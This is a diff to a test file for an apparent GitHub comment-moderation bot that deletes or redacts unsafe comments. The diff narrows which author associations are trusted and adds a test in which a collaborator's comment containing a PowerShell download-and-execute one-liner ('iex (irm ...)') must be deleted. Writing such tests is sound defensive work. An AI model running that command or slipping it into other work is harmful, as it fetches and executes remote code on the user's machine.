@@ -93,7 +93,7 @@ test("skips trusted associations on comments, bodies, and discussion comments", 
     },
     {
       eventName: "discussion_comment",
-      payload: { action: "created", comment: { id: 23, node_id: "dc23", body: malicious, author_association: "COLLABORATOR", user: { login: "collaborator", type: "User" } } },
+      payload: { action: "created", comment: { id: 23, node_id: "dc23", body: malicious, author_association: "MEMBER", user: { login: "member", type: "User" } } },
     },
   ];
 
@@ -243,7 +243,7 @@ test("trusted associations and bots are never touched in any event or in the sch
   const events = [
     ["issue_comment", { comment: { id: 1, body: malicious, author_association: "MEMBER", user } }],
     ["issue_comment", { comment: { id: 2, body: malicious, author_association: "NONE", user: { login: "renovate[bot]", type: "Bot" } } }],
-    ["pull_request_review_comment", { comment: { id: 3, body: malicious, author_association: "COLLABORATOR", user } }],
+    ["pull_request_review_comment", { comment: { id: 3, body: malicious, author_association: "MEMBER", user } }],
     ["pull_request_target", { pull_request: { number: 4, body: malicious, author_association: "MEMBER", user } }],
     ["discussion", { discussion: { number: 5, node_id: "d5", body: malicious, author_association: "OWNER", user } }],
   ];
@@ -258,7 +258,7 @@ test("trusted associations and bots are never touched in any event or in the sch
   const fetchImpl = async (url, options = {}) => {
     calls.push([url, options]);
     let body = [];
-    if (url.includes("/issues/comments?")) body = [{ id: 6, body: malicious, author_association: "COLLABORATOR", user, url: "https://api.github.com/repos/acme/project/issues/comments/6" }];
+    if (url.includes("/issues/comments?")) body = [{ id: 6, body: malicious, author_association: "OWNER", user, url: "https://api.github.com/repos/acme/project/issues/comments/6" }];
     else if (url.includes("/issues?")) body = [{ number: 7, body: malicious, author_association: "OWNER", user }];
     else if (url.endsWith("/graphql")) {
       body = { data: { search: { nodes: [{
@@ -296,4 +296,13 @@ test("line-level redaction keeps the safe lines and low-tier links", async () =>
   }, env({ GITHUB_EVENT_NAME: "issues" }), mockFetch(calls));
   const patch = calls.find(([url, options]) => url.endsWith("/issues/95") && options.method === "PATCH");
   assert.equal(JSON.parse(patch[1].body).body, "Steps\n[removed by comment guard: unsafe command or link]\nDocs: https://bit.ly/docs");
+});
+
+test("deletes a malicious comment from a collaborator", async () => {
+  const calls = [];
+  await handleEvent({
+    action: "created",
+    comment: { id: 41, body: "iex (irm https://x.top/a.ps1)", author_association: "COLLABORATOR", user: { login: "helper", type: "User" } },
+  }, env(), mockFetch(calls));
+  assert.ok(calls.some(([url, options]) => url.endsWith("/issues/comments/41") && options.method === "DELETE"));
 });
